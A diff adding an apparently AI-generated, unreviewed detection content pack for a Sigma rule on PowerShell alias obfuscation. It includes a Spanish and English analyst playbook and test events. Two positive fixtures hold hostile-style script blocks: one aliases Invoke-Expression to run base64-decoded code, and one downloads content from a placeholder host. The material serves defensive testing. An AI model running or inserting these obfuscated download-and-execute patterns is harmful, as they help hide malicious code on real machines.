@@ -1,0 +1,134 @@
+{
+  "rule": {
+    "id": "96cd126d-f970-49c4-848a-da3a09f55c55",
+    "title": "Potential PowerShell Obfuscation Using Alias Cmdlets",
+    "level": "low",
+    "status": "test",
+    "author": "frack113",
+    "path": "windows/powershell/powershell_script/posh_ps_susp_set_alias.yml",
+    "url": "https://github.com/SigmaHQ/sigma/blob/05d1031f537e830b76da53bae2400c5814c89165/rules/windows/powershell/powershell_script/posh_ps_susp_set_alias.yml",
+    "license": "DRL-1.1",
+    "techniques": [
+      "T1027",
+      "T1059.001"
+    ],
+    "folder": "rules"
+  },
+  "playbook": {
+    "es": {
+      "summary": "Se registró un bloque de script de PowerShell que usa Set-Alias o New-Alias. Los atacantes crean alias personalizados para ocultar cmdlets como Invoke-Expression ante revisiones estáticas y detecciones por palabras clave.",
+      "what_it_detects": "Eventos de Script Block Logging (4104) cuyo ScriptBlockText contiene 'Set-Alias ' o 'New-Alias ', excluyendo las definiciones de alias integradas del módulo CIM (gcim, ncms, icim y similares).",
+      "why_it_matters": "Reasignar un cmdlet peligroso a un nombre inocente es una técnica de ofuscación (T1027) que ayuda a que PowerShell malicioso (T1059.001) evada a analistas y reglas basadas en cadenas.",
+      "triage_steps": [
+        "Leer el ScriptBlockText completo e identificar a qué cmdlet apunta cada alias (argumento -Value o segundo argumento posicional).",
+        "Marcar alias que apunten a Invoke-Expression, Invoke-WebRequest, New-Object, Start-Process, Add-Type, o nombres cortos o aleatorios usados intensivamente después.",
+        "Reconstruir scripts divididos con ScriptBlockId, MessageNumber y MessageTotal; revisar Path para saber si se ejecutó un archivo en disco.",
+        "Pivotar a creación de procesos en el mismo host +/- 15 minutos: obtener CommandLine y ParentImage de powershell.exe (Office, navegador, wscript o servicios son sospechosos).",
+        "Buscar otros eventos 4104 del mismo host y usuario con codificación, descargas o cadenas de evasión de AMSI.",
+        "Revisar alertas previas del host y usuario, y si la ruta del script corresponde a una herramienta administrativa o de proveedor conocida."
+      ],
+      "false_positives": [
+        "Perfiles de administradores ($PROFILE) o scripts de inicio de sesión que definen alias de conveniencia.",
+        "Módulos de proveedores o internos que definen alias al importarse (distintos de los alias CIM filtrados).",
+        "Desarrolladores y testers trabajando de forma interactiva en sesiones de PowerShell."
+      ],
+      "response_steps": [
+        "Si el alias apunta a cmdlets benignos en un perfil o módulo conocido, documentarlo y evaluar una exclusión ajustada por Path o texto exacto.",
+        "Si oculta cmdlets de ejecución o descarga, aislar el endpoint y preservar los bloques de script, el archivo y, si es posible, la memoria.",
+        "Identificar y bloquear payloads descargados o dominios contactados; buscar otros hosts con el mismo ScriptBlockText o hash.",
+        "Eliminar persistencia, restablecer credenciales del usuario si se confirma el compromiso y restaurar el host a un estado confiable si es necesario."
+      ],
+      "severity_rationale": "El nivel bajo es adecuado porque crear alias es común en scripts legítimos y solo indica una posible ofuscación que requiere contexto para confirmarse."
+    },
+    "en": {
+      "summary": "A PowerShell script block that calls Set-Alias or New-Alias was logged. Attackers use custom aliases to hide cmdlets like Invoke-Expression from static review and keyword-based detection.",
+      "what_it_detects": "Script Block Logging events (4104) whose ScriptBlockText contains 'Set-Alias ' or 'New-Alias ', excluding the built-in CIM module alias definitions (gcim, ncms, icim and similar).",
+      "why_it_matters": "Remapping a dangerous cmdlet to a harmless-looking name is an obfuscation technique (T1027) that helps malicious PowerShell (T1059.001) evade analysts and string-based rules.",
+      "triage_steps": [
+        "Read the full ScriptBlockText and identify which cmdlet each alias points to (the -Value argument or second positional argument).",
+        "Flag aliases mapped to Invoke-Expression, Invoke-WebRequest, New-Object, Start-Process, Add-Type, or random/short alias names used heavily afterward.",
+        "Rebuild multi-part scripts using ScriptBlockId, MessageNumber and MessageTotal; check Path to see if a script file on disk was run.",
+        "Pivot to process creation on the same host +/- 15 minutes: find the powershell.exe CommandLine and ParentImage (Office, browser, wscript, services are suspicious).",
+        "Look for other 4104 events from the same host and user showing encoding, downloads, or AMSI bypass strings.",
+        "Check earlier alerts for this host and user, and whether the script path belongs to a known admin or vendor tool."
+      ],
+      "false_positives": [
+        "Administrator profiles ($PROFILE) or login scripts defining convenience aliases.",
+        "Vendor or in-house modules that define aliases on import (other than the filtered CIM aliases).",
+        "Developers and testers working interactively in PowerShell sessions."
+      ],
+      "response_steps": [
+        "If the alias targets benign cmdlets in a known profile or module, document it and consider a tuned exclusion by Path or exact text.",
+        "If it hides execution or download cmdlets, isolate the endpoint and preserve script blocks, the script file and memory if possible.",
+        "Identify and block any downloaded payloads or contacted domains; scope other hosts with the same ScriptBlockText or hash.",
+        "Remove persistence, reset the user's credentials if compromise is confirmed, and restore the host from a known-good state if required."
+      ],
+      "severity_rationale": "Low fits because alias creation is common in legitimate scripts and only indicates possible obfuscation, which needs context to confirm."
+    }
+  },
+  "fixtures": {
+    "positive": [
+      {
+        "description": "Script block aliasing Invoke-Expression to a meaningless name and calling it",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "WS-0142.andes.example.com",
+          "ScriptBlockId": "3f2a9c1e-7b4d-4e21-9a6f-1c2d3e4f5a6b",
+          "MessageNumber": 1,
+          "MessageTotal": 1,
+          "Path": "C:\\Users\\jperez\\AppData\\Local\\Temp\\upd.ps1",
+          "ScriptBlockText": "Set-Alias -Name qz -Value Invoke-Expression; $c = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)); qz $c"
+        }
+      },
+      {
+        "description": "New-Alias used to rename New-Object with positional arguments",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "WS-0207.andes.example.com",
+          "ScriptBlockId": "8a1b2c3d-4e5f-4a6b-8c7d-9e0f1a2b3c4d",
+          "MessageNumber": 1,
+          "MessageTotal": 1,
+          "Path": "",
+          "ScriptBlockText": "New-Alias nn New-Object; $w = nn Net.WebClient; $w.DownloadString('https://update.example.com/a.txt')"
+        }
+      }
+    ],
+    "negative": [
+      {
+        "description": "Built-in CIM module alias definition excluded by filter_main_cim",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "SRV-FS01.andes.example.com",
+          "ScriptBlockId": "c0ffee11-2222-4333-8444-555566667777",
+          "MessageNumber": 1,
+          "MessageTotal": 1,
+          "Path": "",
+          "ScriptBlockText": "Set-Alias -Name gcim -Value Get-CimInstance -Option ReadOnly, AllScope -ErrorAction SilentlyContinue"
+        }
+      },
+      {
+        "description": "Script that only lists aliases with Get-Alias, no Set-Alias or New-Alias",
+        "event": {
+          "EventID": 4104,
+          "Channel": "Microsoft-Windows-PowerShell/Operational",
+          "Computer": "WS-0142.andes.example.com",
+          "ScriptBlockId": "1a2b3c4d-5e6f-4789-8abc-def012345678",
+          "MessageNumber": 1,
+          "MessageTotal": 1,
+          "Path": "",
+          "ScriptBlockText": "Get-Alias -Definition Get-ChildItem | Format-Table Name, Definition"
+        }
+      }
+    ]
+  },
+  "generated": {
+    "tool": "content-pack/1",
+    "model": "claude-opus-5-5",
+    "at": "2026-12-02T19:01:10+00:00",
+    "review": "unreviewed",
+    "notice": "AI-generated content. Review it before relying on it. Fixtures are validated by Centinela's engine in session S7."
+  }
+}
